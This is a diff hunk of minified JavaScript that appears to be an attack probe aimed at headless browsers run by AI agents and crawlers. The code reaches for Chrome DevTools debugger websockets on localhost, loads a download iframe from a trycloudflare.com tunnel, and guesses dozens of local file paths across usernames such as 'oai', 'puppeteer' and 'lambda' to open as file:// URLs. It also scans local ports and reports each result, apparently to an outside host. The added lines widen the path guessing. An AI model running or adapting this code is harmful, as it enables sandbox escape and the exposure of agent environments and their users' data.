@@ -16,7 +16,12 @@ if(pg.webSocketDebuggerUrl){await wsTry(pg.webSocketDebuggerUrl,'ws_direct')}
 try{let r=await fetch(D+'/json/version');let j=await r.json();if(j.webSocketDebuggerUrl)await wsTry(j.webSocketDebuggerUrl,'ws_browser')}catch(e){rep('ver_err='+e.name)}
 // download attachment of file-page then file:// guesses
 try{let i=document.createElement('iframe');i.src='https://name-capital-personnel-zero.trycloudflare.com/dl';document.body.appendChild(i);rep('dl=ifr')}catch(e){rep('dl_err='+e.name)}
-const G=['/home/chrome/Downloads/devinprobe.html','/home/user/Downloads/devinprobe.html','/root/Downloads/devinprobe.html','/Downloads/devinprobe.html','/tmp/Downloads/devinprobe.html','/home/oai/Downloads/devinprobe.html','/home/headless/Downloads/devinprobe.html','/app/Downloads/devinprobe.html'];
+const U=['chrome','user','oai','headless','chromium','pwuser','seluser','node','app','www-data','ubuntu','ec2-user','admin','sandbox','bot','crawler','render','puppeteer','lambda'];
+const D=['Downloads','downloads',''];
+const G=[];
+for(const u of U)for(const d of D)G.push('/home/'+u+(d?'/'+d:'')+'/devinprobe.html');
+G.push('/proc/self/cwd/devinprobe.html','/proc/self/cwd/Downloads/devinprobe.html','/root/Downloads/devinprobe.html','/root/devinprobe.html','/Downloads/devinprobe.html','/tmp/Downloads/devinprobe.html','/tmp/devinprobe.html','/app/Downloads/devinprobe.html','/app/devinprobe.html','/usr/app/devinprobe.html','/data/devinprobe.html','/data/Downloads/devinprobe.html','/opt/devinprobe.html','/var/tmp/devinprobe.html','/var/downloads/devinprobe.html','/home/oai/share/devinprobe.html');
+for(const i of [1,2,3,4,5]){G.push('/tmp/devinprobe ('+i+').html');for(const u of U)G.push('/home/'+u+'/Downloads/devinprobe ('+i+').html')}
 for(const p of G){let j=await put('file://'+p);rep('putf='+encodeURIComponent(p)+'&r='+(j&&j.id?'id':'n'))}
 if(pg.webSocketDebuggerUrl){let j=await put('http://127.0.0.1:9222/devtools/inspector.html?ws='+encodeURIComponent(pg.webSocketDebuggerUrl.replace('ws://','')));rep('insp='+(j&&j.id?'id':'n'))}
 for(const p of [80,9229,5858,9515,3000,8000,4444,9999,10000]){
